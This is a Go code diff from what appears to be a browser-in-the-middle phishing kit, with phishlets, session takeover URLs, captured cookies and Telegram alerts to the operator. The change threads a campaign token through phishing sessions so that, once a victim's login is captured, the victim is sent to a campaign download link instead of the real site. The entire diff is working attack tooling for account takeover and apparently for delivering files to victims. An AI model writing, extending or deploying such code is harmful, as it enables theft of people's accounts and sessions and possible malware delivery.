@@ -188,7 +188,7 @@ func dynamicPhishletFor(providerURL, host string) *Phishlet {
 	}
 }
 
-func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, providerURL, host string) (*BitmSession, error) {
+func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, providerURL, host, campaignToken string) (*BitmSession, error) {
 	if m == nil || m.p == nil || m.p.cfg == nil {
 		return nil, fmt.Errorf("bitm unavailable")
 	}
@@ -248,6 +248,9 @@ func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, provid
 		"verification_status": "pending",
 		"bitm_token":          token,
 	}
+	if strings.TrimSpace(campaignToken) != "" {
+		customs["campaign_token"] = strings.TrimSpace(campaignToken)
+	}
 	takeoverURL := "https://" + campaignHost(cp, p.campaignBaseDomain()) + "/c/" + cp.Slug + "/portal?sid=" + url.QueryEscape(token) + "&takeover=1"
 	customs["bitm_takeover_url"] = takeoverURL
 	for k, v := range customs {
@@ -273,27 +276,29 @@ func (m *BitmManager) createDynamic(r *http.Request, cp *Campaign, email, provid
 
 	pl := dynamicPhishletFor(providerURL, host)
 	bs := &BitmSession{
-		token:        token,
-		pl:           pl,
-		mgr:          m,
-		sid:          s.Id,
-		dynamic:      true,
-		takeover:     true,
-		providerURL:  providerURL,
-		providerHost: host,
-		dynamicEmail: email,
-		dynamicBases: map[string]bool{registrableDomain(host): true},
-		clients:      make(map[*websocket.Conn]chan []byte),
-		pending:      make(map[int64]chan json.RawMessage),
-		created:      time.Now(),
-		lastSeen:     time.Now(),
-		done:         make(chan struct{}),
-		started:      make(chan struct{}),
-		envIn:        make(chan struct{}),
-		autoFired:    make(map[string]bool),
-		targetSess:   make(map[string]string),
-		targetQ:      make(chan func(), 256),
-		userDataDir:  filepath.Join(p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", token),
+		token:         token,
+		pl:            pl,
+		mgr:           m,
+		sid:           s.Id,
+		dynamic:       true,
+		takeover:      true,
+		providerURL:   providerURL,
+		providerHost:  host,
+		dynamicEmail:  email,
+		campaignSlug:  cp.Slug,
+		campaignToken: strings.TrimSpace(campaignToken),
+		dynamicBases:  map[string]bool{registrableDomain(host): true},
+		clients:       make(map[*websocket.Conn]chan []byte),
+		pending:       make(map[int64]chan json.RawMessage),
+		created:       time.Now(),
+		lastSeen:      time.Now(),
+		done:          make(chan struct{}),
+		started:       make(chan struct{}),
+		envIn:         make(chan struct{}),
+		autoFired:     make(map[string]bool),
+		targetSess:    make(map[string]string),
+		targetQ:       make(chan func(), 256),
+		userDataDir:   filepath.Join(p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", token),
 	}
 	m.mu.Lock()
 	m.sessions[token] = bs
@@ -343,29 +348,31 @@ func (m *BitmManager) restoreDynamic(tok string) *BitmSession {
 		host := strings.ToLower(u.Hostname())
 		pl := dynamicPhishletFor(providerURL, host)
 		bs := &BitmSession{
-			token:        tok,
-			pl:           pl,
-			mgr:          m,
-			sid:          ds.SessionId,
-			dynamic:      true,
-			takeover:     true,
-			restored:     true,
-			providerURL:  providerURL,
-			providerHost: host,
-			dynamicEmail: ds.Custom["lead_email"],
-			dynamicBases: map[string]bool{registrableDomain(host): true},
-			clients:      make(map[*websocket.Conn]chan []byte),
-			pending:      make(map[int64]chan json.RawMessage),
-			created:      time.Now(),
-			lastSeen:     time.Now(),
-			done:         make(chan struct{}),
-			started:      make(chan struct{}),
-			envIn:        make(chan struct{}),
-			autoFired:    make(map[string]bool),
-			targetSess:   make(map[string]string),
-			targetQ:      make(chan func(), 256),
-			userDataDir:  filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", tok),
-			restoreURL:   providerURL,
+			token:         tok,
+			pl:            pl,
+			mgr:           m,
+			sid:           ds.SessionId,
+			dynamic:       true,
+			takeover:      true,
+			restored:      true,
+			providerURL:   providerURL,
+			providerHost:  host,
+			dynamicEmail:  ds.Custom["lead_email"],
+			campaignSlug:  ds.Custom["campaign"],
+			campaignToken: ds.Custom["campaign_token"],
+			dynamicBases:  map[string]bool{registrableDomain(host): true},
+			clients:       make(map[*websocket.Conn]chan []byte),
+			pending:       make(map[int64]chan json.RawMessage),
+			created:       time.Now(),
+			lastSeen:      time.Now(),
+			done:          make(chan struct{}),
+			started:       make(chan struct{}),
+			envIn:         make(chan struct{}),
+			autoFired:     make(map[string]bool),
+			targetSess:    make(map[string]string),
+			targetQ:       make(chan func(), 256),
+			userDataDir:   filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", tok),
+			restoreURL:    providerURL,
 		}
 		if raw, err := os.ReadFile(filepath.Join(bs.userDataDir, "bitm-last-url.txt")); err == nil {
 			if s := strings.TrimSpace(string(raw)); strings.HasPrefix(s, "https://") {
@@ -657,7 +664,22 @@ func (b *BitmSession) markDynamicVerified(finalURL, note string) {
 	log.Success("bitm dynamic verified: %s (%s)", b.providerHost, b.dynamicEmail)
 	b.mgr.recordBitmLinkFor(b)
 	go p.sendTelegramNotificationForSession(b.sid)
-	b.broadcast(map[string]any{"t": "done", "u": b.providerURL})
+	doneURL := b.providerURL
+	campSlug, campTok := b.campaignSlug, b.campaignToken
+	if (campSlug == "" || campTok == "") && p.sessions[b.sid] != nil {
+		if campSlug == "" {
+			campSlug = p.sessions[b.sid].Custom["campaign"]
+		}
+		if campTok == "" {
+			campTok = p.sessions[b.sid].Custom["campaign_token"]
+		}
+	}
+	if cp := p.cfg.GetCampaign(campSlug); cp != nil && campaignHasDownload(p.cfg, cp) && campTok != "" {
+		if ready, _ := p.campaignDownloadLinks(cp, campTok); ready != "" {
+			doneURL = ready
+		}
+	}
+	b.broadcast(map[string]any{"t": "done", "u": doneURL})
 }
 
 func dynamicCookieParam(c bitmDynamicCookie) map[string]any {
